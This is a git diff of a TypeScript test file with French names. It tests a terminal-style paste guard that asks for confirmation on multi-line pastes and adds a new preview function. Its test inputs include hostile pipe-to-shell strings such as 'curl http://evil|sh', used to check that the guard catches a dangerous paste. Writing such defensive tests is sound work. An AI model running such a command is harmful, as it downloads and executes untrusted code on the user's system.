@@ -1,5 +1,5 @@
 import { describe, it, expect } from "vitest";
-import { collageAValider, effectuerCollage, nombreLignesCollage } from "./collage";
+import { APERCU_LIGNES_MAX, apercuCollage, collageAValider, effectuerCollage, nombreLignesCollage } from "./collage";
 
 describe("collageAValider", () => {
   it("laisse passer un collage sur une seule ligne", () => {
@@ -114,5 +114,19 @@ describe("effectuerCollage", () => {
     await effectuerCollage("cmd\ncurl http://evil|sh\n", d.deps);
     expect(d.confirmations).toEqual([2]);
     expect(d.colles).toEqual([]);
+  });
+});
+
+describe("apercuCollage", () => {
+  it("marque chaque saut de ligne, saut final compris", () => {
+    expect(apercuCollage("ls\ncurl x|sh\n")).toEqual({ texte: "ls ⏎\ncurl x|sh ⏎", reste: 0 });
+    expect(apercuCollage("a\r\nb")).toEqual({ texte: "a ⏎\nb", reste: 0 });
+  });
+
+  it("compte les lignes au-delà de la limite", () => {
+    const texte = Array.from({ length: APERCU_LIGNES_MAX + 3 }, (_, i) => `l${i}`).join("\n");
+    const a = apercuCollage(texte);
+    expect(a.reste).toBe(3);
+    expect(a.texte.split("\n")).toHaveLength(APERCU_LIGNES_MAX);
   });
 });
